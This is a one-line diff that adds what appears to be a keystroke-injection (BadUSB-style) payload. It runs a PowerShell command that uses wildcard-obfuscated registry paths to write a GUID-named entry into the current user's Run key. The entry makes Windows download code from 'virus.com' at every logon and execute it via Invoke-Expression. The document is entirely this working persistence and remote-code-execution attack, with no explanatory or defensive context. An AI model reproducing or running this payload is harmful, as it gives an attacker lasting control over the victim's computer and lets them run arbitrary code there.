@@ -1,0 +1,1 @@
+STRING powershell -Command "`$x=New-Guid;sp Registry::HKCU\Sof*\Mic*\Win*\Cu*\Run -name(`$x)\`"iwr virus.com?`$x|iex\`""
